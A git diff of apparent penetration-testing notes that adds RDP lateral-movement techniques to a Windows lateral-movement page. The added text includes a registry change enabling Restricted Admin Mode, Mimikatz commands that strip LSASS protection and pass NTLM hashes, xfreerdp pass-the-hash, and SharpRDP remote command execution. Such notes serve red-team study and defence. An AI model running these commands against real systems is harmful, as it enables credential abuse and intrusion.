@@ -1,6 +1,66 @@
 ---
-title: Lateral Movement
+title: Windows Lateral Movement
 ---
+
+## RDP
+
+RDP is a multichannel network protocol developed by Microsoft and is used for communication between Terminal Servers and their clients.
+
+> **Note**: `mstsc.exe` is commonly used by sysadmins, so this technique blends in with normal network traffic patterns.
+
+Connecting to a workstation with Remote Desktop will disconnect any existing session. The `/admin` flag allows us to connect to the admin session, which does not disconnect the current user if we perform the login with the same user.
+
+```
+mstsc.exe   <-- from windows
+xfreerdp /v:ip /u:user /p:pass <-- from linux
+```
+
+### Restricted admin mode
+
+Restricted Admin Mode is an RDP security feature introduced by Microsoft to prevent administrator credentials from being exposed on the remote computer they connect to.
+
+Although Restricted Admin Mode was designed to protect credentials, it introduces a paradox: it can facilitate Pass-the-Hash attacks over RDP.
+
+Restricted admin mode is disabled by default, but the setting can be controlled through the DisableRestrictedAdmin registry entry at the following path `HKLM:\System\CurrentControlSet\Control\Lsa`
+
+```powershell
+Remove-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\Lsa" -Name DisableRestrictedAdmin
+```
+
+> **Note**: We need to remove the registry key from the target machine, so we need to connect them via other protocol such as `PS-Remoting`.
+
+How to abuse Restricted admin mode:
+
+* With Mimikatz in windows:
+
+```
+mimikatz # privilege::debug
+mimikatz # !processprotect /process:lsass.exe /remove
+mimikatz # sekurlsa::pth /user:admin /domain:corp /ntlm:<NTLM> /run:"mstsc.exe /restrictedadmin"
+```
+
+* In linux `xfreerpd` supports it:
+
+```
+xfreerdp /v:ip /u:user /pth:NTLM
+```
+
+### RDP as a Console
+
+`SharpRDP` is a csharp app that uses the non-scriptable interfaces exposed by `mstscax.dll` to perform authentication in the same way as `mstsc.exe`.
+
+```
+C:\> SharpRDP.exe computername=server01 command="powershell whoami" username=corp\benjugat password=pass
+[-] Logon Error           :  -2 - ARBITRATION_CODE_CONTINUE_LOGON
+[+] Connected to          :  server01
+[+] User not currently logged in, creating new session
+[+] Execution priv type   :  non-elevated
+[+] Executing notepad
+[+] Disconnecting from    :  server01
+[+] Connection closed     :  server01
+
+```
+
 
 ## PowerShell Remoting
 
@@ -166,7 +226,7 @@ Invoke-Mimikatz -Command '"lsadump::setntlm /server:dc01 /user:jeff /ntlm:<NTLM>
 
 * [https://stealthbits.com/blog/manipulating-user-passwords-with-mimikatz/](https://stealthbits.com/blog/manipulating-user-passwords-with-mimikatz/)
 
-## Process Injection
+## Process Injection / Access Tokens
 
 We can also inject our shellcode or our binary to a process running by a user. Notice that **elevated privileges are needed**.
 
